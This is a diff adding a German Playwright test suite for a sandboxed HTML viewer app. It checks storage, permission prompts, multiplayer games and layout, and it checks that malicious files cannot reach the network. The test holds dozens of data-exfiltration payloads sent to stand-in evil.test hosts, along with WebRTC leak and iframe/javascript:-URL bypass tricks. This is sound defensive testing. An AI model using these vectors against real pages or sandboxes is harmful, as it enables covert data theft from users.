@@ -1,0 +1,173 @@
+/* HTML-Öffner im echten Browser prüfen: node tests/oeffner.browser.js [Ordner für Bilder] [Teil des Namens einer Prüfung]
+   Braucht Playwright mit Chromium. Alle Teile laufen gleichzeitig, jeder mit eigenem Speicher.
+   Fremde Server gibt es nur scheinbar: Jeder Name unter evil.test führt zu einem Lauscher auf diesem Rechner. */
+const {chromium} = require("playwright"), assert = require("node:assert/strict"), dgram = require("node:dgram"), fs = require("node:fs"), http = require("node:http"), net = require("node:net"), path = require("node:path");
+const root = path.join(__dirname, ".."), shots = process.argv[2];
+const wait = ms => new Promise(done => setTimeout(done, ms));
+async function until(test, what, ms = 12000) { for (const end = Date.now() + ms; Date.now() < end; await wait(50)) { const v = await test(); if (v) return v; } throw new Error(`Zeit abgelaufen: ${what}`); }
+
+/* Was eine bösartige Datei versuchen kann, um Daten hinauszubekommen. Jeder Weg ruft seinen eigenen Namen auf. */
+const at = n => `https://${n}.evil.test/x?geheim=1`, js = s => `<script>${s}</script>`;
+const get = n => `fetch("${at(n)}",{mode:"no-cors"}).catch(()=>{})`;
+const framed = s => js(`{const f=document.createElement("iframe");f.srcdoc=${JSON.stringify(`<script>${s}</script>`).replace(/<\//g, "<\\/")};document.documentElement.append(f)}`);
+const STAYING = { // Laufen gemeinsam in einer Datei
+  fetch: n => js(get(n)), xhr: n => js(`{const x=new XMLHttpRequest;x.open("GET","${at(n)}");x.send()}`), beacon: n => js(`navigator.sendBeacon("${at(n)}","g")`),
+  ws: n => js(`new WebSocket("wss://${n}.evil.test/")`), events: n => js(`new EventSource("${at(n)}")`), transport: n => js(`try{new WebTransport("https://${n}.evil.test:443/")}catch(e){}`),
+  img: n => `<img src="${at(n)}">`, svg: n => `<svg><image href="${at(n)}" width="9" height="9"/></svg>`, video: n => `<video src="${at(n)}" autoplay muted></video>`,
+  css: n => `<link rel="stylesheet" href="${at(n)}">`, cssimport: n => `<style>@import "${at(n)}";</style>`, background: n => `<div style="background:url(${at(n)})">x</div>`, font: n => `<style>@font-face{font-family:q;src:url(${at(n)})}p{font-family:q}</style><p>Text</p>`,
+  script: n => `<script src="${at(n)}"></script>`, module: n => js(`import("${at(n)}").catch(()=>{})`), worker: n => js(`new Worker(URL.createObjectURL(new Blob([${JSON.stringify(get(n))}])))`),
+  iframe: n => `<iframe src="${at(n)}"></iframe>`, object: n => `<object data="${at(n)}"></object>`, embed: n => `<embed src="${at(n)}">`,
+  prefetch: n => `<link rel="prefetch" href="${at(n)}">`, preload: n => `<link rel="preload" as="image" href="${at(n)}">`, modulepreload: n => `<link rel="modulepreload" href="${at(n)}">`, rules: n => `<script type="speculationrules">{"prefetch":[{"urls":["${at(n)}"],"eagerness":"immediate"}]}</script>`,
+  srcdoc: n => framed(get(n)), blobframe: n => js(`{const f=document.createElement("iframe");f.src=URL.createObjectURL(new Blob([${JSON.stringify(`<script>${get(n)}</script>`).replace(/<\//g, "<\\/")}],{type:"text/html"}));document.documentElement.append(f)}`),
+  dataframe: n => js(`{const f=document.createElement("iframe");f.src="data:text/html,"+encodeURIComponent(${JSON.stringify(`<script>${get(n)}</script>`).replace(/<\//g, "<\\/")});document.documentElement.append(f)}`),
+  popup: n => js(`window.open("${at(n)}")`), ping: n => `<a id="p" href="#x" ping="${at(n)}">x</a>` + js(`p.click()`), blankform: n => `<form id="b" target="_blank" action="${at(n)}"></form>` + js(`b.submit()`),
+  top: n => js(`try{top.location="${at(n)}"}catch(e){}`), hull: n => js(`try{parent.location="${at(n)}"}catch(e){}`), download: n => js(`{const a=document.createElement("a");a.href="${at(n)}";a.download="x";a.click()}`),
+};
+const LEAVING = { // Verlassen den Rahmen, deshalb je eine Datei
+  form: n => `<form id="f" method="post" action="${at(n)}"></form>` + js(`f.submit()`),
+  location: n => js(`location.href="${at(n)}"`), refresh: n => `<meta http-equiv="refresh" content="0;url=${at(n)}">`, nativelink: n => `<a id="a" href="${at(n)}">x</a>` + js(`a.addEventListener("click",e=>e.stopPropagation());a.click()`),
+  todata: n => js(`location.href="data:text/html,"+encodeURIComponent(${JSON.stringify(`<script>${get(n)}</script>`).replace(/<\//g, "<\\/")})`), toblob: n => js(`location.href=URL.createObjectURL(new Blob([${JSON.stringify(`<script>${get(n)}</script>`).replace(/<\//g, "<\\/")}],{type:"text/html"}))`),
+  // Ein Browser beendet diesen „Kommentar“ sofort. Sein Skript liefe vor unserem Schutz, wenn der erst danach eingesetzt würde.
+  comment: n => `<!--><script>${get(n)}</script>--><!doctype html><p>x</p>`,
+};
+const rtc = port => `try{const p=new RTCPeerConnection({iceServers:[{urls:"stun:127.0.0.1:${port}"}]});p.createDataChannel("a");p.createOffer().then(o=>p.setLocalDescription(o))}catch(e){}`;
+const PEERS = { // WebRTC ohne Freigabe, auch über Umwege
+  direkt: s => js(s), rahmen: s => framed(s), markup: s => `<iframe srcdoc="${`<script>${s}</script>`.replace(/"/g, "&quot;")}"></iframe>`, schatten: s => `<div id="h"></div>` + js(`{const f=document.createElement("iframe");f.srcdoc=${JSON.stringify(`<script>${s}</script>`).replace(/<\//g, "<\\/")};h.attachShadow({mode:"closed"}).append(f)}`),
+  template: s => `<div><template shadowrootmode="closed"><iframe srcdoc="${`<script>${s}</script>`.replace(/"/g, "&quot;")}"></iframe></template></div>`, adresse: s => js(`{const f=document.createElement("iframe");f.src="javascript:"+encodeURIComponent(${JSON.stringify(s)});document.documentElement.append(f)}`),
+  getarnt: s => js(`{const f=document.createElement("iframe");f.src=" java\\nscript:"+encodeURIComponent(${JSON.stringify(s)});document.documentElement.append(f)}`),
+  leer: s => `<iframe id="q"></iframe>` + js(`try{window.RTCPeerConnection=q.contentWindow.RTCPeerConnection}catch(e){};setTimeout(()=>{${s}},100)`), kommentar: s => `<!--><script>${s}</script>--><!doctype html><p>x</p>`,
+};
+
+(async () => {
+  const server = http.createServer((q, a) => { const f = path.join(root, path.basename(new URL(q.url, "http://x").pathname) || "index.html"); if (!fs.existsSync(f)) { a.statusCode = 404; return a.end(); } a.setHeader("content-type", f.endsWith(".js") ? "text/javascript" : f.endsWith(".png") ? "image/png" : "text/html"); a.end(fs.readFileSync(f)); });
+  await new Promise(done => server.listen(0, "localhost", done));
+  const caught = new Set(), trap = net.createServer(c => { c.on("data", d => { for (const m of d.toString("latin1").matchAll(/([a-z]+)\.evil\.test/g)) caught.add(m[1]); c.destroy(); }); c.on("error", () => {}); });
+  await new Promise(done => trap.listen(0, "127.0.0.1", done));
+  const env = Object.fromEntries(Object.entries(process.env).filter(([k]) => !/proxy/i.test(k)));
+  const url = `http://localhost:${server.address().port}/`, browser = await chromium.launch({env, args: ["--disable-features=WebRtcHideLocalIpsWithMdns", `--host-resolver-rules=MAP *.evil.test 127.0.0.1:${trap.address().port}`]}), problems = [];
+
+  async function device(more = {}) {
+    const context = await browser.newContext({viewport: {width: 390, height: 745}, hasTouch: true, ...more}), page = await context.newPage();
+    page.on("pageerror", e => problems.push(e.message)); await page.goto(url);
+    return page;
+  }
+  const appOf = page => page.frameLocator("#frame iframe").frameLocator("iframe");
+  const pick = (page, name, html) => page.setInputFiles("#file", {name, mimeType: "text/html", buffer: Buffer.from(html)});
+  const load = async (page, html, name = "probe.html") => { await pick(page, name, html); await page.locator("#frame.ready").waitFor(); return appOf(page); };
+  const home = async page => { await page.click("#handle"); await page.click("#menu-home"); await page.locator("#home").waitFor(); };
+  const yes = async page => { await wait(550); await page.locator("#ask-yes:visible,#ask-go:visible").click(); };
+  const shot = async (page, name) => { if (shots) await page.screenshot({path: path.join(shots, `${name}.png`)}); };
+  const doc = (body, head = "") => `<!doctype html><html lang="de"><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>Probe</title>${head}</head><body>${body}</body></html>`;
+
+  const parts = {
+    async "Keine Leiste: Die App füllt den ganzen Bildschirm, der Griff führt zurück"() {
+      const page = await device(), app = await load(page, doc(`<h1>Hallo</h1><script>document.body.append(innerWidth+"x"+innerHeight)</script>`, `<meta name="theme-color" content="#123456"><style>body{background:#fe8;margin:0}</style>`));
+      await app.getByText("390x745").waitFor(); assert.equal(await page.locator("#bar").count(), 0);
+      assert.equal(await page.locator('meta[name="theme-color"]').first().getAttribute("content"), "#123456"); await shot(page, "griff-wach");
+      await until(async () => !await page.locator("#handle.awake").count(), "Griff wird schmal"); await wait(350); await shot(page, "griff");
+      const bar = await page.locator("#handle i").boundingBox(); assert.ok(bar.width <= 6 && bar.x > 380, "schmaler Strich am Rand");
+      await page.click("#handle"); assert.match(await page.textContent("#menu"), /Probe.*Kein Zugriff aufs Internet/s); await wait(250); await shot(page, "menue");
+      await page.mouse.click(40, 600); assert.equal(await page.locator("#menu[open]").count(), 0, "Tippen daneben schließt das Menü");
+      const b = await page.locator("#handle").boundingBox(); await page.mouse.move(b.x + 12, b.y + 38); await page.mouse.down(); await page.mouse.move(200, 400, {steps: 4}); await page.mouse.move(30, 560, {steps: 4}); await page.mouse.up();
+      assert.equal(await page.locator("#menu[open]").count(), 0, "Ziehen öffnet kein Menü"); const c = await page.locator("#handle").boundingBox(); assert.ok(c.x < 5 && Math.abs(c.y + 38 - 560) < 4, "Griff links unten");
+      await page.click("#handle"); await wait(250); await shot(page, "menue-links"); await page.click("#menu-home"); assert.ok(await page.locator("#home").isVisible());
+      assert.equal(await page.locator('meta[name="theme-color"]').first().getAttribute("content"), "#f2f2f7"); await page.reload(); await page.locator(".app", {hasText: "Probe"}).click(); await until(async () => (await page.locator("#handle").boundingBox())?.x < 1, "Griff bleibt links");
+      await page.goBack(); await page.locator("#home").waitFor();
+    },
+    async "Speicher: bleibt erhalten, gilt je App, hat eine Grenze und übersteht das Neuladen der App"() {
+      const page = await device(), html = doc(`<p id="o"></p><button id="n">Neu</button><script>localStorage.setItem("n",+(localStorage.n||0)+1);o.textContent="Start "+localStorage.n;n.onclick=()=>location.reload()</script>`);
+      let app = await load(page, html); await app.getByText("Start 1").waitFor(); await app.locator("#n").click(); await app.getByText("Start 2").waitFor(); await page.click("#handle"); await page.click("#menu-reload"); await app.getByText("Start 3").waitFor();
+      await home(page); await page.reload(); await page.locator(".app", {hasText: "Probe"}).click(); await app.getByText("Start 4").waitFor(); await home(page);
+      app = await load(page, doc(`<p id="o"></p><script>let t="";try{for(let i=0;i<30;i++)localStorage.setItem("k"+i,"x".repeat(1e6))}catch(e){t=e.name}
+        for(let i=0;i<300;i++)localStorage.setItem("z",String(i)); parent.parent.postMessage({viewer:"data",key:"y",value:"y".repeat(9e6)},"*"); o.textContent=t+" "+localStorage.length+" "+(localStorage.n||"leer")</script>`), "zwei.html");
+      await app.getByText("QuotaExceededError 10 leer").waitFor(); await wait(300); await page.reload(); // 9 volle Einträge und z
+      const kept = await page.evaluate(() => new Promise(ok => { const r = indexedDB.open("html-viewer"); r.onsuccess = () => { const q = r.result.transaction("data").objectStore("data"), a = q.getAll(); a.onsuccess = () => ok(a.result.map(o => [Object.keys(o).length, o.z, o.n])); }; }));
+      assert.deepEqual(kept.sort(), [[1, undefined, "4"], [10, "299", undefined]].sort());
+    },
+    async "Bösartige Datei: Kein Weg führt ohne Erlaubnis ins Netz"() {
+      const page = await device(), all = doc(Object.entries(STAYING).map(([n, f]) => f(n)).join("\n")), windows = []; page.context().on("page", p => windows.push(p.url()));
+      await load(page, all);
+      await Promise.all([wait(4000), ...Object.entries(LEAVING).map(async ([n, f]) => { const p = await device(); p.context().on("page", x => windows.push(x.url())); await pick(p, "x.html", f(n)); await wait(3500); assert.equal(p.url(), url); await p.context().close(); })]);
+      assert.deepEqual([...caught], [], "Der Lauscher hat nichts gehört"); assert.deepEqual(windows, []); assert.equal(page.url(), url); assert.ok(await page.locator("#ask[open]").count(), "Der Öffner fragt nach"); await shot(page, "frage-boese");
+      const open = await browser.newPage(); await open.route("**/offen", r => r.fulfill({body: all, contentType: "text/html"})); await open.goto(`${url}offen`).catch(() => {}); await until(() => caught.size >= 15, "Gegenprobe: ohne Öffner kommt fast alles an");
+    },
+    async "Bösartige Datei: keine direkte Verbindung zu anderen Geräten, auch nicht über Umwege"() {
+      const run = async (html, open) => { const d = dgram.createSocket("udp4"); let hits = 0; d.on("message", () => hits++); await new Promise(done => d.bind(0, "127.0.0.1", done)); const p = await device(); if (open) await p.setContent(html(rtc(d.address().port))); else await pick(p, "x.html", html(rtc(d.address().port))); await wait(4000); d.close(); await p.context().close(); return hits; };
+      const [control, ...hits] = await Promise.all([run(PEERS.direkt, true), ...Object.values(PEERS).map(h => run(h))]);
+      assert.ok(control > 0, "Gegenprobe: ohne Schutz kommen Pakete an"); assert.deepEqual(Object.fromEntries(Object.keys(PEERS).map((k, i) => [k, hits[i]])), Object.fromEntries(Object.keys(PEERS).map(k => [k, 0])));
+    },
+    async "Bösartige Datei: kein Zugriff auf den Öffner, keine Endlosschleife, keine Fragenflut"() {
+      const page = await device(), app = await load(page, doc(`<p id="o"></p><script>const t=[];for(const f of [()=>top.document.title,()=>parent.document.title,()=>top.indexedDB,()=>indexedDB.open("html-viewer"),()=>document.cookie="a=b;"+(document.cookie||[].x.y)])try{f();t.push("offen")}catch(e){t.push("zu")}o.textContent=t.join(" ");for(let i=0;i<5000;i++)window.open("https://a"+i+".evil.test/")</script>`));
+      await app.getByText("zu zu zu zu zu").waitFor(); for (let i = 0; i < 2; i++) { await page.locator("#ask[open]").waitFor(); await page.click("#ask-no"); await wait(150); } await wait(400); assert.equal(await page.locator("#ask[open]").count(), 0, "Nach zwei Absagen ist Ruhe");
+      await home(page); await pick(page, "schleife.html", doc(`<script>location.reload()</script>`)); await until(async () => /ständig neu geladen/.test(await page.textContent("#toast")), "Schleife beendet"); assert.ok(await page.locator("#home").isVisible());
+      const t = Date.now(); await load(page, "<!--a-->".repeat(3000) + "<p>Da</p>", "kommentare.html"); await app.getByText("Da").waitFor(); assert.ok(Date.now() - t < 5000, "Viele Kommentare halten nichts auf");
+    },
+    async "Internet: fragt einmal je Adresse, merkt sich die Antwort und lässt nur Erlaubtes durch"() {
+      const page = await device(), calls = []; await page.context().route(/example\.test/, r => { calls.push(new URL(r.request().url()).host); return r.fulfill({body: "Sonne", headers: {"access-control-allow-origin": "*"}}); });
+      const html = doc(`<p id="o">…</p><script>const g=h=>fetch("https://"+h+"/w").then(r=>r.text(),()=>"gesperrt");Promise.all([g("api.example.test"),g("api.example.test")]).then(async a=>{o.textContent=a[0]+" / "+(a[0]==="Sonne"?await g("anders.example.test"):"-")})</script>`), app = await load(page, html);
+      await app.getByText("gesperrt / -").waitFor(); await page.locator("#ask[open]").waitFor(); assert.deepEqual(await page.locator("#ask-list li").allTextContents(), ["api.example.test"]); await wait(300); await shot(page, "frage"); await page.click("#ask-no");
+      await wait(200); await home(page); await page.locator(".app", {hasText: "Probe"}).click(); await app.getByText("gesperrt / -").waitFor(); await wait(900); assert.equal(await page.locator("#ask[open]").count(), 0, "keine zweite Frage"); assert.deepEqual(calls, []);
+      await page.click("#handle"); await page.click("#menu-net"); await page.click("#ask-yes"); assert.equal(await page.locator("#ask[open]").count(), 1, "zu frühes Tippen zählt nicht"); await yes(page);
+      await app.getByText("Sonne / gesperrt").waitFor(); assert.deepEqual([...new Set(calls)], ["api.example.test"]); await page.locator("#ask[open]").waitFor(); assert.deepEqual(await page.locator("#ask-list li").allTextContents(), ["anders.example.test"]); await page.click("#ask-no");
+      await wait(200); await page.click("#handle"); assert.match(await page.textContent("#menu-info"), /^Internet: api\.example\.test$/); await page.click("#menu-home"); await page.click("#edit"); await page.locator(".app", {hasText: "Probe"}).click(); await wait(350); await shot(page, "details"); await page.click("#app-net"); await until(async () => await page.textContent("#app-web") === "Kein Zugriff aufs Internet", "Freigabe weg"); await page.click("#app-cancel"); await page.click("#edit");
+      calls.length = 0; await page.locator(".app", {hasText: "Probe"}).click(); await app.getByText("gesperrt / -").waitFor(); assert.deepEqual(calls, []);
+    },
+    async "Links, Dateien, Standort und Zwischenablage gehen nur über die Rückfrage"() {
+      const page = await device({geolocation: {latitude: 52.5, longitude: 13.4}, permissions: ["geolocation", "clipboard-read", "clipboard-write"], acceptDownloads: true}), opened = []; await page.context().route(/example\.test/, r => r.fulfill({body: "<script>document.title=String(window.opener)</script>", contentType: "text/html"})); page.context().on("page", p => opened.push(p));
+      const app = await load(page, doc(`<p id="o"></p><a href="https://seite.example.test/a?b=1">Link</a><a href="#ziel">Sprung</a><button id="d">Sichern</button><button id="g">Ort</button><button id="z">Einfügen</button><button id="l">Weg</button><h2 id="ziel" style="margin-top:2000px">Ziel</h2>
+        <script>const q=t=>o.textContent=t;d.onclick=()=>{const a=document.createElement("a"),u=URL.createObjectURL(new Blob(["a;b"],{type:"text/html"}));a.href=u;a.download="Liste\\u202Etxt.csv";a.click();URL.revokeObjectURL(u)};g.onclick=()=>navigator.geolocation.getCurrentPosition(p=>q("Ort "+p.coords.latitude),e=>q("Ort nein "+e.code));z.onclick=()=>navigator.clipboard.readText().then(t=>q("Text "+t),e=>q(e.name));l.onclick=()=>location.href="https://seite.example.test/weg"</script>`));
+      await app.getByText("Link").click(); await page.locator("#ask[open]").waitFor(); assert.equal(await page.textContent("#ask-title"), "seite.example.test öffnen?"); assert.equal(opened.length, 0); await yes(page); await until(() => opened.length === 1, "neuer Tab"); await until(async () => (await opened[0].title()) === "null", "ohne Zugriff auf den Öffner"); await opened[0].close();
+      await app.getByText("Sprung").click(); await until(() => app.locator("#ziel").evaluate(e => scrollY > 500 && location.hash === "#ziel"), "Sprungziel"); await app.locator("#o").evaluate(() => scrollTo(0, 0));
+      await app.locator("#d").click(); await page.locator("#ask[open]").waitFor(); assert.match(await page.textContent("#ask-list"), /^Liste_txt\.csv \(1 KB\)$/); const [file] = await Promise.all([page.waitForEvent("download"), yes(page)]); assert.equal(file.suggestedFilename(), "Liste_txt.csv"); assert.equal(fs.readFileSync(await file.path(), "utf8"), "a;b");
+      await wait(150); await app.locator("#g").click(); await page.locator("#ask[open]").waitFor(); await yes(page); await app.getByText("Ort 52.5").waitFor();
+      await page.evaluate(() => navigator.clipboard.writeText("kopiert")); await wait(150); await app.locator("#z").click(); await page.locator("#ask[open]").waitFor(); await page.click("#ask-no"); await app.getByText("NotAllowedError").waitFor(); await wait(150); await app.locator("#z").click(); await page.locator("#ask[open]").waitFor(); await yes(page); await app.getByText("Text kopiert").waitFor();
+      await wait(150); await app.locator("#l").click(); await page.locator("#ask[open]").waitFor(); assert.match(await page.textContent("#ask-list"), /^https:\/\/seite\.example\.test\//); await page.click("#ask-no"); await app.locator("#l").waitFor(); assert.equal(page.url(), url);
+    },
+    async "Eigene Datei an der Stelle einer Standardapp bekommt deren Rechte nicht"() {
+      const page = await device(); await page.click("#first-standard"); await page.locator(".standard", {hasText: "Steinrennen"}).click(); await page.locator(".app", {hasText: "Steinrennen"}).click(); const app = appOf(page); await app.locator("#solo-go").waitFor();
+      assert.equal(await app.locator("body").evaluate(() => typeof RTCPeerConnection), "function"); await page.click("#handle"); assert.match(await page.textContent("#menu-info"), /nur zum Spielen mit anderen/); await page.click("#menu-home");
+      await pick(page, "Steinrennen.html", doc(`<p id="o"></p><script>try{new RTCPeerConnection;o.textContent="offen"}catch(e){o.textContent=e.name}</script>`)); await page.locator("#same-dialog[open]").waitFor(); await page.getByText("Bestehende App ersetzen").click(); await app.getByText("NotAllowedError").waitFor(); await page.locator("#ask[open]").waitFor(); assert.match(await page.textContent("#ask-list"), /Andere Geräte/);
+    },
+    async "App aus mehreren Dateien: Stil, Bild, Skript und Unterseite"() {
+      const page = await device(), file = (name, mimeType, text) => ({name, mimeType, buffer: Buffer.from(text)}), app = appOf(page);
+      await page.setInputFiles("#file", [file("index.html", "text/html", doc(`<img id="b" src="bild.svg"><p id="o"></p><a href="zwei.html">Weiter</a><script src="app.js"></script>`, `<link rel="stylesheet" href="stil.css"><link rel="icon" href="bild.svg">`)), file("zwei.html", "text/html", doc(`<p>Seite zwei</p><script>document.body.append(localStorage.s)</script>`)),
+        file("stil.css", "text/css", "p{color:rgb(1,2,3)}"), file("app.js", "text/javascript", `localStorage.s="gemerkt";o.textContent="Skript läuft"`), file("bild.svg", "image/svg+xml", `<svg xmlns="http://www.w3.org/2000/svg" width="40" height="30"><rect width="40" height="30" fill="red"/></svg>`)]);
+      await app.getByText("Skript läuft").waitFor(); assert.deepEqual(await app.locator("#o").evaluate(e => [getComputedStyle(e).color, b.naturalWidth]), ["rgb(1, 2, 3)", 40]); await wait(700); assert.equal(await page.locator("#ask[open]").count(), 0, "keine Frage nach der eigenen Adresse"); await app.getByText("Weiter").click(); await app.getByText("gemerkt").waitFor();
+      await home(page); assert.match(await page.locator(".app img").getAttribute("src"), /^data:image\/svg\+xml;base64,/); await until(() => page.locator(".app img").evaluate(i => i.naturalWidth > 0), "Symbol geladen");
+    },
+    async "Rennen zu zweit geht auch im Öffner"() {
+      await Promise.all(["Steinrennen", "Wortregen"].map(async game => {
+        const clients = new Map(), [host, ben] = await Promise.all([0, 1].map(async () => {
+          const page = await device(); await page.context().routeWebSocket(/peerjs/, ws => { // Verhält sich wie der PeerJS-Server
+            const id = new URL(ws.url()).searchParams.get("id"), send = m => ws.send(JSON.stringify(m)); if (clients.has(id)) return send({type: "ID-TAKEN"});
+            clients.set(id, send); ws.onClose(() => clients.delete(id)); setTimeout(() => send({type: "OPEN"}), 20);
+            ws.onMessage(t => { const m = JSON.parse(t); if (m.type === "HEARTBEAT") return; const to = clients.get(m.dst); if (to) to({...m, src: id}); else send({type: "EXPIRE", src: m.dst}); });
+          });
+          await page.click("#first-standard"); await page.locator(".standard", {hasText: game}).click(); await page.locator(".app", {hasText: game}).click(); const app = appOf(page); await app.locator("body").waitFor(); await wait(600);
+          for (const name of ["Weiter", "Los geht’s"]) { const b = app.getByRole("button", {name}); if (await b.count() && await b.first().isVisible()) { await b.first().click(); await wait(500); } }
+          await app.locator("#multi-go").click(); await wait(400); return {page, app};
+        }));
+        await host.app.locator("#be-host").click(); await wait(400); await host.app.locator("#name").fill("Anna"); await host.app.locator("#create").click(); await until(async () => /^\d{4}$/.test((await host.app.locator("#lobby-code").textContent()).trim()), `${game}: Lobby offen`);
+        const code = (await host.app.locator("#lobby-code").textContent()).trim(); await ben.app.locator("#be-guest").click(); await wait(400); await ben.app.locator("#name").fill("Ben"); await ben.app.locator("#code").fill(code); await ben.app.locator("#enter").click();
+        await host.app.getByRole("button", {name: "Zulassen"}).first().click({timeout: 15000}); await until(async () => /dabei/.test(await ben.app.locator("#lobby-title").textContent()), `${game}: zugelassen`); await shot(ben.page, `lobby-${game}`);
+        await host.app.locator("#start-race").click(); await until(() => ben.app.locator("#board").isVisible(), `${game}: Rennen läuft`); assert.equal(await ben.page.locator("#ask[open]").count(), 0, "Standardapps fragen nicht nach Internet");
+      }));
+    },
+    async "Aussparungen des Bildschirms bleiben frei und nehmen die Farbe der App an"() {
+      const page = await device(), session = await page.context().newCDPSession(page); await session.send("Emulation.setSafeAreaInsetsOverride", {insets: {top: 59, bottom: 34}});
+      const app = await load(page, doc(`<script>document.body.append(innerWidth+"x"+innerHeight)</script>`, `<meta name="theme-color" content="#224466">`)); await app.getByText("390x652").waitFor();
+      assert.equal(await page.locator("#viewer").evaluate(e => getComputedStyle(e).backgroundColor), "rgb(34, 68, 102)"); await wait(400); await shot(page, "aussparung");
+    },
+    async "Passt auch dunkel, quer und auf großen Bildschirmen"() {
+      await Promise.all([["dunkel", {colorScheme: "dark"}], ["quer", {viewport: {width: 740, height: 340}}], ["gross", {viewport: {width: 1280, height: 800}, hasTouch: false}]].map(async ([name, more]) => {
+        const page = await device(more), app = await load(page, doc(`<p>Text</p><script>window.open("https://seite.example.test/")</script>`)); await app.getByText("Text").waitFor(); await page.locator("#ask[open]").waitFor(); await wait(400); await shot(page, `frage-${name}`); await page.click("#ask-no"); await wait(150); await page.click("#handle"); await wait(250); await shot(page, `menue-${name}`);
+        const [m, v] = [await page.locator("#menu").boundingBox(), page.viewportSize()]; assert.ok(m.x >= 0 && m.y >= 0 && m.x + m.width <= v.width && m.y + m.height <= v.height, `Menü passt ins Bild: ${name}`);
+      }));
+    },
+  };
+  let failed = 0; const only = process.argv[3];
+  await Promise.all(Object.entries(parts).filter(([n]) => !only || n.includes(only)).map(async ([name, run]) => { const t = Date.now(); try { await run(); console.log(`ok  ${name} (${((Date.now() - t) / 1000).toFixed(1)} s)`); } catch (e) { failed++; console.error(`FEHLER  ${name}\n${e.stack.slice(0, 1200)}`); } }));
+  if (problems.length) { failed++; console.error("Fehler auf der Seite:", [...new Set(problems)]); }
+  console.log(failed ? `${failed} fehlgeschlagen` : "Alles bestanden"); process.exitCode = failed ? 1 : 0;
+  await browser.close(); server.close(); trap.close();
+})();
